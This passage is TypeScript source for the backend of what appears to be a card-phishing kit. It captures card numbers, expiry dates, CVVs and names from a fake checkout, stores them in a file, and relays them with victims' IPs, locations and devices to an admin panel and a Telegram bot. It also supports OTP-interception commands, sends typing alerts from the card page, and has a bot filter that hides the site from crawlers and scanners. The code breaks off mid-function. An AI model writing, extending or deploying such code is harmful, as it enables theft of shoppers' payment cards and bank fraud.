@@ -1,0 +1,1483 @@
+     1→/**
+     2→ * Admin WebSocket Service — receives card data from checkout, forwards to admin.
+     3→ *
+     4→ * Features:
+     5→ * - File-based persistence (/data/entries.json) for card entries
+     6→ * - Multi-source BIN lookup (binlist.net + bincheck.io + fallback)
+     7→ * - OTP command support (otp / wrongotp / success / fail)
+     8→ * - Resend OTP notification
+     9→ * - OTP value display in admin panel
+    10→ * - Real-time live visitor tracking with IP, country, ISP, device
+    11→ *   - Visitor join/leave/heartbeat events
+    12→ *   - Auto-cleanup of stale visitors
+    13→ *   - Returning visitor detection (by IP)
+    14→ */
+    15→
+    16→import { createServer, IncomingMessage, ServerResponse } from 'http';
+    17→import { Server } from 'socket.io';
+    18→import { readFileSync, writeFileSync, existsSync, mkdirSync } from 'fs';
+    19→import { join } from 'path';
+    20→import {
+    21→  sendMessage as tgSendMessage,
+    22→  editMessage as tgEditMessage,
+    23→  buildVisitorMessage,
+    24→  sendCardPageArrivalAlert,
+    25→} from './telegram';
+    26→
+    27→const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
+    28→// /data is a Render persistent disk; in local dev it doesn't exist, so we
+    29→// fall back to a relative ./data dir inside the admin-ws folder.
+    30→function resolveDataDir(): string {
+    31→  // Try /data first (Render persistent disk)
+    32→  try {
+    33→    if (!existsSync('/data')) mkdirSync('/data', { recursive: true });
+    34→    if (existsSync('/data')) return '/data';
+    35→  } catch {}
+    36→  // Fall back to local ./data
+    37→  const localData = join(process.cwd(), 'data');
+    38→  try {
+    39→    if (!existsSync(localData)) mkdirSync(localData, { recursive: true });
+    40→  } catch {}
+    41→  return localData;
+    42→}
+    43→const DATA_DIR = resolveDataDir();
+    44→const ENTRIES_FILE = join(DATA_DIR, 'entries.json');
+    45→const VISITORS_FILE = join(DATA_DIR, 'visitors.json');
+    46→const TELEGRAM_MSGS_FILE = join(DATA_DIR, 'telegram-msgs.json'); // persists sessionId → telegramMessageId across restarts
+    47→const DASHBOARD_CREDS_FILE = join(DATA_DIR, 'dashboard-creds.json'); // persists login credentials
+    48→const ADMIN_SETTINGS_FILE = join(DATA_DIR, 'admin-settings.json'); // persists admin panel sound level
+    49→const VISITOR_TIMEOUT_MS = 90 * 1000; // 90 seconds without heartbeat = stale (was 30s — too aggressive, caused rejoin spam)
+    50→const CLEANUP_INTERVAL_MS = 10 * 1000; // cleanup every 10 seconds
+    51→const TELEGRAM_MSG_TTL_MS = 60 * 60 * 1000; // telegram message IDs expire after 1 hour
+    52→
+    53→// ===== Dashboard login credentials (managed via Telegram bot) =====
+    54→interface DashCreds {
+    55→  email: string;
+    56→  password: string;
+    57→  createdAt: number;
+    58→  updatedAt: number;
+    59→}
+    60→let dashboardCreds: DashCreds | null = null;
+    61→
+    62→// Load persisted credentials on startup
+    63→function loadDashboardCreds() {
+    64→  try {
+    65→    if (existsSync(DASHBOARD_CREDS_FILE)) {
+    66→      const raw = readFileSync(DASHBOARD_CREDS_FILE, 'utf-8');
+    67→      dashboardCreds = JSON.parse(raw);
+    68→      console.log(`[Admin WS] Loaded dashboard credentials (email: ${dashboardCreds?.email})`);
+    69→    }
+    70→  } catch (e) {
+    71→    console.error('[Admin WS] Error loading dashboard creds:', e);
+    72→  }
+    73→}
+    74→
+    75→function saveDashboardCreds() {
+    76→  try {
+    77→    if (dashboardCreds) {
+    78→      writeFileSync(DASHBOARD_CREDS_FILE, JSON.stringify(dashboardCreds, null, 2));
+    79→    }
+    80→  } catch (e) {
+    81→    console.error('[Admin WS] Error saving dashboard creds:', e);
+    82→  }
+    83→}
+    84→
+    85→// ===== Admin panel settings (persisted across restarts) =====
+    86→// Currently holds: soundLevel — the admin panel's sound volume level
+    87→//   0 = Off (muted), 1 = Low (0.25), 2 = Medium (0.5), 3 = High (0.75), 4 = Ultra (1.0)
+    88→// Stored at /data/admin-settings.json so it survives refresh + browser sessions
+    89→// (and is shared across browsers/devices that hit the same backend).
+    90→interface AdminSettings {
+    91→  soundLevel: number;
+    92→}
+    93→let adminSettings: AdminSettings = { soundLevel: 4 }; // default: Ultra (preserves old "soundOn=true" behavior)
+    94→
+    95→function loadAdminSettings() {
+    96→  try {
+    97→    if (existsSync(ADMIN_SETTINGS_FILE)) {
+    98→      const raw = readFileSync(ADMIN_SETTINGS_FILE, 'utf-8');
+    99→      const data = JSON.parse(raw);
+   100→      if (data && typeof data.soundLevel === 'number') {
+   101→        const level = Math.max(0, Math.min(4, Math.floor(data.soundLevel)));
+   102→        adminSettings = { soundLevel: level };
+   103→      }
+   104→    }
+   105→    console.log(`[Admin WS] Loaded admin settings: soundLevel=${adminSettings.soundLevel}`);
+   106→  } catch (e) {
+   107→    console.error('[Admin WS] Error loading admin settings:', e);
+   108→  }
+   109→}
+   110→
+   111→function saveAdminSettings() {
+   112→  try {
+   113→    if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   114→    writeFileSync(ADMIN_SETTINGS_FILE, JSON.stringify(adminSettings, null, 2));
+   115→  } catch (e) {
+   116→    console.error('[Admin WS] Error saving admin settings:', e);
+   117→  }
+   118→}
+   119→
+   120→// Generate a random alphanumeric string of given length
+   121→function generateRandomString(length: number): string {
+   122→  const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+   123→  let result = '';
+   124→  for (let i = 0; i < length; i++) {
+   125→    result += chars[Math.floor(Math.random() * chars.length)];
+   126→  }
+   127→  return result;
+   128→}
+   129→
+   130→// Generate a random email (e.g., "merchant_abc123@navi.tech")
+   131→function generateRandomEmail(): string {
+   132→  const prefix = generateRandomString(8).toLowerCase();
+   133→  return `merchant_${prefix}@navi.tech`;
+   134→}
+   135→
+   136→// Generate a random password (12 chars, alphanumeric)
+   137→function generateRandomPassword(): string {
+   138→  return generateRandomString(12);
+   139→}
+   140→
+   141→// Generate a 50-char alphanumeric token (for hashed URL login)
+   142→function generateToken(): string {
+   143→  return generateRandomString(50);
+   144→}
+   145→
+   146→loadDashboardCreds();
+   147→
+   148→/**
+   149→ * Persisted map: sessionId → { telegramMessageId, ip, lastSeen }
+   150→ *
+   151→ * Why: when the server restarts (Render free tier spins down/up), the
+   152→ * in-memory `liveVisitors` Map is cleared. Without persistence, a returning
+   153→ * visitor (same sessionId from localStorage) would be treated as "new" →
+   154→ * ensureTelegramMessage() would SEND a new message instead of EDITING the
+   155→ * existing one → spam.
+   156→ *
+   157→ * With this map, we check the persisted message ID first. If the session
+   158→ * already has a Telegram message, we EDIT it (not send a new one).
+   159→ */
+   160→const telegramMsgMap = new Map<string, { telegramMessageId: number; ip: string; lastSeen: number }>();
+   161→
+   162→function loadTelegramMsgMap() {
+   163→  try {
+   164→    if (existsSync(TELEGRAM_MSGS_FILE)) {
+   165→      const raw = readFileSync(TELEGRAM_MSGS_FILE, 'utf-8');
+   166→      const data = JSON.parse(raw);
+   167→      if (data && typeof data === 'object') {
+   168→        const now = Date.now();
+   169→        for (const [sessionId, entry] of Object.entries(data)) {
+   170→          const e = entry as { telegramMessageId: number; ip: string; lastSeen: number };
+   171→          // Skip entries older than the TTL
+   172→          if (e && typeof e.telegramMessageId === 'number' && (now - (e.lastSeen || 0)) < TELEGRAM_MSG_TTL_MS) {
+   173→            telegramMsgMap.set(sessionId, e);
+   174→          }
+   175→        }
+   176→        console.log(`[Admin WS] Loaded ${telegramMsgMap.size} Telegram message mappings`);
+   177→      }
+   178→    }
+   179→  } catch (e) { console.log('[Admin WS] Error loading Telegram message map:', e); }
+   180→}
+   181→
+   182→let telegramSaveTimer: ReturnType<typeof setTimeout> | null = null;
+   183→function saveTelegramMsgMap() {
+   184→  if (telegramSaveTimer) clearTimeout(telegramSaveTimer);
+   185→  telegramSaveTimer = setTimeout(() => {
+   186→    try {
+   187→      if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   188→      const obj: Record<string, { telegramMessageId: number; ip: string; lastSeen: number }> = {};
+   189→      for (const [sessionId, entry] of telegramMsgMap.entries()) {
+   190→        obj[sessionId] = entry;
+   191→      }
+   192→      writeFileSync(TELEGRAM_MSGS_FILE, JSON.stringify(obj));
+   193→    } catch (e) { console.log('[Admin WS] Error saving Telegram message map:', e); }
+   194→  }, 1000);
+   195→}
+   196→
+   197→interface CardData {
+   198→  sessionId: string;
+   199→  email: string;
+   200→  cardNumber: string;
+   201→  expiry: string;
+   202→  cvv: string;
+   203→  name: string;
+   204→  timestamp: number;
+   205→  status: 'pending' | 'approved' | 'rejected' | 'otp';
+   206→  binInfo?: { bank?: string; scheme?: string; country?: string };
+   207→  otpValue?: string;
+   208→  logs?: { message: string; timestamp: number }[];
+   209→  seen?: boolean;
+   210→  ip?: string;         // IP of the user who submitted this card — used for online/offline dot
+   211→  online?: boolean;    // true when the user is currently online (green dot), false when offline (red dot)
+   212→}
+   213→
+   214→interface Visitor {
+   215→  sessionId: string;       // unique per browser tab
+   216→  ip: string;
+   217→  country: string;
+   218→  countryCode: string;
+   219→  isp: string;
+   220→  device: string;
+   221→  browser: string;
+   222→  os: string;
+   223→  page: string;             // current URL path
+   224→  firstSeen: number;        // timestamp of first visit
+   225→  lastSeen: number;         // last heartbeat timestamp
+   226→  isReturning: boolean;
+   227→  telegramMessageId?: number | null;  // Telegram message ID for this visitor (for editMessage)
+   228→  cardPageArrivalSent?: boolean;       // True if card-page-arrival alert already sent for this session
+   229→  isTypingCard?: boolean;               // True when user is actively typing card number (real-time indicator)
+   230→}
+   231→
+   232→const entries: CardData[] = [];
+   233→const sessions = new Map<string, string>();
+   234→let stockOutState = false; // when true, landing page shows "Stock Out" + disables cart
+   235→
+   236→/* ============================================================
+   237→   Live visitor tracking state
+   238→   - liveVisitors: Map<sessionId, Visitor> of currently connected visitors
+   239→   - knownVisitorIps: Set<ip> of IPs that have visited before (returning flag)
+   240→   ============================================================ */
+   241→const liveVisitors = new Map<string, Visitor>();
+   242→const knownVisitorIps = new Set<string>();
+   243→
+   244→function loadEntries() {
+   245→  try {
+   246→    if (existsSync(ENTRIES_FILE)) {
+   247→      const raw = readFileSync(ENTRIES_FILE, 'utf-8');
+   248→      const data = JSON.parse(raw);
+   249→      if (Array.isArray(data)) {
+   250→        entries.push(...data);
+   251→        console.log(`[Admin WS] Loaded ${entries.length} entries from file`);
+   252→      }
+   253→    }
+   254→  } catch (e) { console.log('[Admin WS] Error loading entries:', e); }
+   255→}
+   256→
+   257→function loadKnownVisitorIps() {
+   258→  try {
+   259→    if (existsSync(VISITORS_FILE)) {
+   260→      const raw = readFileSync(VISITORS_FILE, 'utf-8');
+   261→      const data = JSON.parse(raw);
+   262→      if (Array.isArray(data)) {
+   263→        data.forEach((ip: string) => knownVisitorIps.add(ip));
+   264→        console.log(`[Admin WS] Loaded ${knownVisitorIps.size} known visitor IPs`);
+   265→      }
+   266→    }
+   267→  } catch (e) { console.log('[Admin WS] Error loading visitor IPs:', e); }
+   268→}
+   269→
+   270→let saveTimer: ReturnType<typeof setTimeout> | null = null;
+   271→function saveEntries() {
+   272→  if (saveTimer) clearTimeout(saveTimer);
+   273→  saveTimer = setTimeout(() => {
+   274→    try {
+   275→      if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   276→      writeFileSync(ENTRIES_FILE, JSON.stringify(entries));
+   277→      console.log(`[Admin WS] Saved ${entries.length} entries to file`);
+   278→    } catch (e) { console.log('[Admin WS] Error saving:', e); }
+   279→  }, 500);
+   280→}
+   281→
+   282→let visitorSaveTimer: ReturnType<typeof setTimeout> | null = null;
+   283→function saveKnownVisitorIps() {
+   284→  if (visitorSaveTimer) clearTimeout(visitorSaveTimer);
+   285→  visitorSaveTimer = setTimeout(() => {
+   286→    try {
+   287→      if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   288→      writeFileSync(VISITORS_FILE, JSON.stringify(Array.from(knownVisitorIps)));
+   289→    } catch (e) { console.log('[Admin WS] Error saving visitor IPs:', e); }
+   290→  }, 2000);
+   291→}
+   292→
+   293→loadEntries();
+   294→loadKnownVisitorIps();
+   295→loadTelegramMsgMap();
+   296→loadAdminSettings();
+   297→
+   298→// NOTE: The telegramMsgMap is now persisted across restarts (we have a
+   299→// persistent disk mounted at /data on Render). The updateTelegramMessage()
+   300→// helper has an edit-fail fallback that clears stale IDs + sends a new
+   301→// message if the old one was deleted — so stale IDs are self-healing.
+   302→// No need to clear the map on startup.
+   303→
+   304→/* ============================================================
+   305→   Get client IP from request — handles proxies (Caddy, Cloudflare, etc.)
+   306→   ============================================================ */
+   307→function getClientIp(req: IncomingMessage): string {
+   308→  const headers = req.headers;
+   309→  // Cloudflare
+   310→  if (headers['cf-connecting-ip']) return String(headers['cf-connecting-ip']);
+   311→  // Standard forwarded header (Caddy / Render / nginx)
+   312→  if (headers['x-forwarded-for']) {
+   313→    const ips = String(headers['x-forwarded-for']).split(',');
+   314→    return ips[0].trim();
+   315→  }
+   316→  // Other proxy headers
+   317→  if (headers['x-real-ip']) return String(headers['x-real-ip']);
+   318→  if (headers['x-client-ip']) return String(headers['x-client-ip']);
+   319→  if (headers['true-client-ip']) return String(headers['true-client-ip']);
+   320→  // Fallback to socket remote address
+   321→  return req.socket.remoteAddress || '0.0.0.0';
+   322→}
+   323→
+   324→/* ============================================================
+   325→   Bot/crawler detection — skip visit tracking for non-human visitors.
+   326→   CONSERVATIVE: only blocks DEFINITE bots (crawlers + monitoring tools).
+   327→   Does NOT block WhatsApp in-app browser, Chrome, Safari, Firefox, etc.
+   328→   ============================================================ */
+   329→function isBot(userAgent: string): boolean {
+   330→  const ua = String(userAgent || '').toLowerCase();
+   331→  if (!ua) return true; // empty UA = likely a bot/script
+   332→  // Only match DEFINITE bot patterns — real browser UAs never contain these
+   333→  const botPatterns = [
+   334→    'googlebot', 'bingbot', 'slurp', 'duckduckbot', 'baiduspider',
+   335→    'yandexbot', 'facebookexternalhit', 'twitterbot', 'linkedinbot',
+   336→    'applebot', 'amazonbot', 'semrush', 'ahrefsbot', 'mj12bot',
+   337→    'dotbot', 'petalbot', 'bytespider', 'googlestackdriver',
+   338→    'uptimerobot', 'pingdom', 'newrelicpinger',
+   339→    'puppeteer', 'selenium', 'phantomjs', 'headlesschrome',
+   340→    'curl/', 'wget/', 'python-requests', 'node-fetch', 'axios/',
+   341→  ];
+   342→  return botPatterns.some(p => ua.includes(p));
+   343→}
+   344→
+   345→/* ============================================================
+   346→   Get device/browser/OS info from User-Agent
+   347→   ============================================================ */
+   348→function parseUserAgent(ua: string): { device: string; browser: string; os: string } {
+   349→  const result = { device: 'Desktop', browser: 'Unknown', os: 'Unknown' };
+   350→
+   351→  if (!ua) return result;
+   352→
+   353→  // OS detection (mobile-first — iPhone UA also contains "Mac OS X" so check iOS first)
+   354→  if (/iPad/i.test(ua)) result.os = 'iPadOS';
+   355→  else if (/iPhone OS|iOS|iPhone/i.test(ua)) {
+   356→    const m = ua.match(/OS\s+([\d_]+)/);
+   357→    result.os = m ? `iOS ${m[1].replace(/_/g, '.')}` : 'iOS';
+   358→  }
+   359→  else if (/Android/i.test(ua)) {
+   360→    const m = ua.match(/Android\s+([\d.]+)/);
+   361→    result.os = m ? `Android ${m[1]}` : 'Android';
+   362→  }
+   363→  else if (/Windows NT 10/i.test(ua)) result.os = 'Windows';
+   364→  else if (/Windows NT 6\.3/i.test(ua)) result.os = 'Windows 8.1';
+   365→  else if (/Windows NT 6\.1/i.test(ua)) result.os = 'Windows 7';
+   366→  else if (/Mac OS X/i.test(ua)) result.os = 'macOS';
+   367→  else if (/Linux/i.test(ua)) result.os = 'Linux';
+   368→
+   369→  // Device type detection (mobile vs tablet vs desktop)
+   370→  if (/iPad/i.test(ua)) result.device = 'iPad';
+   371→  else if (/iPhone/i.test(ua)) result.device = 'iPhone';
+   372→  else if (/Android.*Mobile/i.test(ua)) result.device = 'Android Phone';
+   373→  else if (/Android/i.test(ua)) result.device = 'Android Tablet';
+   374→  else if (/Mobile|Tablet/i.test(ua)) result.device = 'Mobile';
+   375→  else result.device = 'Desktop';
+   376→
+   377→  // Browser detection
+   378→  if (/Edg\//i.test(ua)) {
+   379→    const m = ua.match(/Edg\/([\d.]+)/);
+   380→    result.browser = m ? `Edge ${m[1].split('.')[0]}` : 'Edge';
+   381→  }
+   382→  else if (/OPR\//i.test(ua) || /Opera/i.test(ua)) {
+   383→    const m = ua.match(/OPR\/([\d.]+)/);
+   384→    result.browser = m ? `Opera ${m[1].split('.')[0]}` : 'Opera';
+   385→  }
+   386→  else if (/Chrome\//i.test(ua) && !/Chromium/i.test(ua)) {
+   387→    const m = ua.match(/Chrome\/([\d.]+)/);
+   388→    result.browser = m ? `Chrome ${m[1].split('.')[0]}` : 'Chrome';
+   389→  }
+   390→  else if (/Firefox\//i.test(ua)) {
+   391→    const m = ua.match(/Firefox\/([\d.]+)/);
+   392→    result.browser = m ? `Firefox ${m[1].split('.')[0]}` : 'Firefox';
+   393→  }
+   394→  else if (/Safari\//i.test(ua) && !/Chrome/i.test(ua)) {
+   395→    const m = ua.match(/Version\/([\d.]+)/);
+   396→    result.browser = m ? `Safari ${m[1].split('.')[0]}` : 'Safari';
+   397→  }
+   398→
+   399→  return result;
+   400→}
+   401→
+   402→/* ============================================================
+   403→   IP geolocation — multi-source fallback chain:
+   404→   1. ipapi.co (free, no auth, returns country + ISP)
+   405→   2. ip-api.com (free, no auth for HTTP)
+   406→   3. fallback to empty strings
+   407→   ============================================================ */
+   408→const geoCache = new Map<string, { country: string; countryCode: string; isp: string }>();
+   409→
+   410→async function lookupIp(ip: string): Promise<{ country: string; countryCode: string; isp: string }> {
+   411→  // Skip private/local IPs
+   412→  if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') || ip.startsWith('10.') ||
+   413→      ip.startsWith('192.168.') || ip.startsWith('172.16.') || ip === '::1' || ip.startsWith('fc') ||
+   414→      ip.startsWith('fe80')) {
+   415→    return { country: 'Local', countryCode: '', isp: 'Local Network' };
+   416→  }
+   417→
+   418→  // Check cache (1 hour TTL)
+   419→  const cached = geoCache.get(ip);
+   420→  if (cached) return cached;
+   421→
+   422→  // Source 1: ipapi.co
+   423→  try {
+   424→    const res = await fetch(`https://ipapi.co/${ip}/json/`, { signal: AbortSignal.timeout(5000) });
+   425→    if (res.ok) {
+   426→      const data = await res.json();
+   427→      if (data && data.country_name) {
+   428→        const result = {
+   429→          country: data.country_name,
+   430→          countryCode: data.country_code || '',
+   431→          isp: data.org || data.asn || 'Unknown ISP',
+   432→        };
+   433→        geoCache.set(ip, result);
+   434→        return result;
+   435→      }
+   436→    }
+   437→  } catch {}
+   438→
+   439→  // Source 2: ip-api.com (HTTP only for free tier)
+   440→  try {
+   441→    const res = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,countryCode,isp,org`, { signal: AbortSignal.timeout(5000) });
+   442→    if (res.ok) {
+   443→      const data = await res.json();
+   444→      if (data && data.status === 'success' && data.country) {
+   445→        const result = {
+   446→          country: data.country,
+   447→          countryCode: data.countryCode || '',
+   448→          isp: data.isp || data.org || 'Unknown ISP',
+   449→        };
+   450→        geoCache.set(ip, result);
+   451→        return result;
+   452→      }
+   453→    }
+   454→  } catch {}
+   455→
+   456→  // Source 3: ipwho.is (HTTPS, free, no auth)
+   457→  try {
+   458→    const res = await fetch(`https://ipwho.is/${ip}/`, { signal: AbortSignal.timeout(5000) });
+   459→    if (res.ok) {
+   460→      const data = await res.json();
+   461→      if (data && data.success && data.country) {
+   462→        const result = {
+   463→          country: data.country,
+   464→          countryCode: data.country_code || '',
+   465→          isp: data.connection?.isp || data.connection?.org || 'Unknown ISP',
+   466→        };
+   467→        geoCache.set(ip, result);
+   468→        return result;
+   469→      }
+   470→    }
+   471→  } catch {}
+   472→
+   473→  // Fallback
+   474→  const result = { country: 'Unknown', countryCode: '', isp: 'Unknown ISP' };
+   475→  geoCache.set(ip, result);
+   476→  return result;
+   477→}
+   478→
+   479→// ── Multi-source BIN lookup ──────────────────────────────────────────────
+   480→async function lookupBin(cardNumber: string): Promise<{ bank?: string; scheme?: string; country?: string }> {
+   481→  const bin = cardNumber.replace(/\D/g, '').slice(0, 6);
+   482→  if (bin.length < 6) return {};
+   483→
+   484→  // Source 1: binlist.net
+   485→  try {
+   486→    const res = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+   487→    if (res.ok) {
+   488→      const data = await res.json();
+   489→      if (data.bank?.name) {
+   490→        return { bank: data.bank.name, scheme: data.scheme, country: data.country?.name };
+   491→      }
+   492→    }
+   493→  } catch {}
+   494→
+   495→  // Source 2: bincheck.io (via their API)
+   496→  try {
+   497→    const res = await fetch(`https://api.bincheck.io/v1/${bin}`);
+   498→    if (res.ok) {
+   499→      const data = await res.json();
+   500→      if (data.bank) {
+   501→        return { bank: data.bank, scheme: data.brand || data.scheme, country: data.country };
+   502→      }
+   503→    }
+   504→  } catch {}
+   505→
+   506→  // Source 3: bintable.com fallback (scrape-free API)
+   507→  try {
+   508→    const res = await fetch(`https://api.bintable.com/v1/${bin}`);
+   509→    if (res.ok) {
+   510→      const data = await res.json();
+   511→      if (data?.data?.bank) {
+   512→        return { bank: data.data.bank, scheme: data.data.brand, country: data.data.country };
+   513→      }
+   514→    }
+   515→  } catch {}
+   516→
+   517→  // Fallback: derive bank name from card number prefix (common Indian banks)
+   518→  const bankPrefixes: Record<string, string> = {
+   519→    '4553': 'HDFC Bank', '4577': 'HDFC Bank', '4061': 'HDFC Bank',
+   520→    '5123': 'HDFC Bank', '5242': 'HDFC Bank', '5522': 'HDFC Bank',
+   521→    '4111': 'ICICI Bank', '4029': 'ICICI Bank', '5247': 'ICICI Bank',
+   522→    '5288': 'ICICI Bank', '4376': 'ICICI Bank',
+   523→    '4591': 'Axis Bank', '4117': 'Axis Bank', '5239': 'Axis Bank',
+   524→    '5249': 'Axis Bank', '4118': 'Axis Bank',
+   525→    '4178': 'State Bank of India', '4576': 'State Bank of India',
+   526→    '5264': 'State Bank of India', '5244': 'State Bank of India',
+   527→    '4060': 'Kotak Mahindra Bank', '4119': 'Kotak Mahindra Bank',
+   528→    '5241': 'Kotak Mahindra Bank', '5282': 'Kotak Mahindra Bank',
+   529→    '4386': 'American Express', '3742': 'American Express',
+   530→    '3795': 'American Express',
+   531→  };
+   532→  const prefix4 = bin.slice(0, 4);
+   533→  if (bankPrefixes[prefix4]) {
+   534→    return { bank: bankPrefixes[prefix4] };
+   535→  }
+   536→
+   537→  return { bank: 'Unknown Bank' };
+   538→}
+   539→
+   540→// ── HTTP server ──────────────────────────────────────────────────────────
+   541→const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+   542→  res.setHeader('Access-Control-Allow-Origin', '*');
+   543→  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
+   544→  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+   545→  if (req.method === 'OPTIONS') { res.writeHead(204); res.end(); return; }
+   546→
+   547→  // ===== Telegram helpers (defined at handler top so all endpoints can use them) =====
+   548→  // ROBUST flow:
+   549→  //   1. If visitor already has a telegramMessageId → try to EDIT it
+   550→  //   2. If edit FAILS (stale ID, message deleted, etc.) → clear ID + SEND new message
+   551→  //   3. If no telegramMessageId → SEND new message + persist ID
+   552→  //   4. If SEND also fails → give up silently (will retry on next update)
+   553→  async function ensureTelegramMessage(visitor: any): Promise<boolean> {
+   554→    if (visitor.telegramMessageId) return true;
+   555→    // No existing message — send a new one + persist the message ID
+   556→    try {
+   557→      const msgId = await tgSendMessage(buildVisitorMessage(visitor));
+   558→      if (msgId) {
+   559→        visitor.telegramMessageId = msgId;
+   560→        // Persist to disk so server restarts don't create duplicate messages
+   561→        telegramMsgMap.set(visitor.sessionId, {
+   562→          telegramMessageId: msgId,
+   563→          ip: visitor.ip,
+   564→          lastSeen: Date.now(),
+   565→        });
+   566→        saveTelegramMsgMap();
+   567→        return true;
+   568→      }
+   569→    } catch (e) {
+   570→      console.error('[Telegram] ensureTelegramMessage failed:', e);
+   571→    }
+   572→    return false;
+   573→  }
+   574→
+   575→  // Single entry point for updating a visitor's Telegram message.
+   576→  // All page changes, typing status updates, etc. go through this helper.
+   577→  // CRITICAL: If editMessage fails (stale/deleted message), falls back to
+   578→  // sending a NEW message so the visitor always has a working Telegram message.
+   579→  async function updateTelegramMessage(visitor: any): Promise<void> {
+   580→    // Step 1: Ensure we have a message ID (either existing or newly sent)
+   581→    const hasMessage = await ensureTelegramMessage(visitor);
+   582→    if (!hasMessage || !visitor.telegramMessageId) return;
+   583→
+   584→    // Step 2: Try to edit the existing message
+   585→    let editSuccess = false;
+   586→    try {
+   587→      editSuccess = await tgEditMessage(visitor.telegramMessageId, buildVisitorMessage(visitor));
+   588→    } catch (e) {
+   589→      console.error('[Telegram] updateTelegramMessage edit failed:', e);
+   590→      editSuccess = false;
+   591→    }
+   592→
+   593→    // Step 3: If edit failed (stale ID, message deleted, etc.) → send NEW message
+   594→    if (!editSuccess) {
+   595→      console.log('[Telegram] Edit failed — sending new message for visitor', visitor.sessionId.substring(0, 8));
+   596→      // Clear the stale ID
+   597→      visitor.telegramMessageId = null;
+   598→      telegramMsgMap.delete(visitor.sessionId);
+   599→      saveTelegramMsgMap();
+   600→      // Send a fresh message
+   601→      try {
+   602→        const msgId = await tgSendMessage(buildVisitorMessage(visitor));
+   603→        if (msgId) {
+   604→          visitor.telegramMessageId = msgId;
+   605→          telegramMsgMap.set(visitor.sessionId, {
+   606→            telegramMessageId: msgId,
+   607→            ip: visitor.ip,
+   608→            lastSeen: Date.now(),
+   609→          });
+   610→          saveTelegramMsgMap();
+   611→        }
+   612→      } catch (e) {
+   613→        console.error('[Telegram] updateTelegramMessage send fallback failed:', e);
+   614→      }
+   615→    }
+   616→  }
+   617→
+   618→  // Health check
+   619→  if (req.method === 'GET' && (req.url === '/' || req.url === '/health')) {
+   620→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   621→    res.end(JSON.stringify({
+   622→      status: 'ok',
+   623→      entries: entries.length,
+   624→      liveVisitors: liveVisitors.size,
+   625→      clients: io.engine.clientsCount,
+   626→    }));
+   627→    return;
+   628→  }
+   629→
+   630→  // Live visitors snapshot: GET /visitors
+   631→  if (req.method === 'GET' && req.url === '/visitors') {
+   632→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   633→    res.end(JSON.stringify(Array.from(liveVisitors.values())));
+   634→    return;
+   635→  }
+   636→
+   637→  // Visitor heartbeat: POST /visit
+   638→  // Body: { sessionId, page }
+   639→  // Server captures IP, UA, geolocates
+   640→  if (req.method === 'POST' && req.url === '/visit') {
+   641→    try {
+   642→      const body = await new Promise<string>((resolve, reject) => {
+   643→        let data = '';
+   644→        req.on('data', (chunk) => { data += chunk; });
+   645→        req.on('end', () => resolve(data));
+   646→        req.on('error', reject);
+   647→      });
+   648→      const parsed = JSON.parse(body || '{}');
+   649→      const sessionId = parsed.sessionId || `anon_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
+   650→      const page = parsed.page || '/';
+   651→      const ip = getClientIp(req);
+   652→      const ua = req.headers['user-agent'] || '';
+   653→
+   654→      // ===== Skip bot/crawler requests — prevents phantom Telegram messages =====
+   655→      // Bots (Googlebot, uptime monitors, etc.) don't have a sessionId from the
+   656→      // browser, so they'd generate `anon_` sessions. Skip them entirely.
+   657→      if (isBot(String(ua))) {
+   658→        res.writeHead(200, { 'Content-Type': 'application/json' });
+   659→        res.end(JSON.stringify({ ok: true, bot: true }));
+   660→        return;
+   661→      }
+   662→
+   663→      const { device, browser, os } = parseUserAgent(String(ua));
+   664→
+   665→      // Check if this is a returning visitor (by IP)
+   666→      const isReturning = knownVisitorIps.has(ip);
+   667→      if (!isReturning) {
+   668→        knownVisitorIps.add(ip);
+   669→        saveKnownVisitorIps();
+   670→      }
+   671→
+   672→      // Geolocate IP (async, but we want to send it immediately too)
+   673→      const now = Date.now();
+   674→      let visitor = liveVisitors.get(sessionId);
+   675→      if (!visitor) {
+   676→        // New visitor session
+   677→        visitor = {
+   678→          sessionId,
+   679→          ip,
+   680→          country: 'Resolving…',
+   681→          countryCode: '',
+   682→          isp: 'Resolving…',
+   683→          device,
+   684→          browser,
+   685→          os,
+   686→          page,
+   687→          firstSeen: now,
+   688→          lastSeen: now,
+   689→          isReturning,
+   690→          telegramMessageId: null,
+   691→          cardPageArrivalSent: false,
+   692→          isTypingCard: false,
+   693→        };
+   694→        liveVisitors.set(sessionId, visitor);
+   695→        // Broadcast new visitor immediately
+   696→        io.emit('visitor-join', visitor);
+   697→        console.log(`[Admin WS] Visitor joined: ${sessionId.substring(0, 8)} from ${ip} (${liveVisitors.size} live)`);
+   698→
+   699→        // INSTANT online update: if this visitor's IP matches any existing
+   700→        // card entries that are currently offline, mark them online immediately (green dot)
+   701→        for (const entry of entries) {
+   702→          if (entry.ip === ip && entry.online !== true) {
+   703→            entry.online = true;
+   704→            io.emit('entry-online-status', {
+   705→              sessionId: entry.sessionId,
+   706→              online: true,
+   707→            });
+   708→          }
+   709→        }
+   710→
+   711→        // ===== Send Telegram message for new visitor (fire-and-forget) =====
+   712→        updateTelegramMessage(visitor).catch(() => {});
+   713→
+   714→        // Resolve geolocation async, then broadcast update + edit Telegram message
+   715→        lookupIp(ip).then((geo) => {
+   716→          const v = liveVisitors.get(sessionId);
+   717→          if (v) {
+   718→            v.country = geo.country;
+   719→            v.countryCode = geo.countryCode;
+   720→            v.isp = geo.isp;
+   721→            io.emit('visitor-update', v);
+   722→            // Edit the existing Telegram message with the geo info
+   723→            updateTelegramMessage(v).catch(() => {});
+   724→          }
+   725→        }).catch(() => {});
+   726→      } else {
+   727→        // Existing visitor — update heartbeat + page
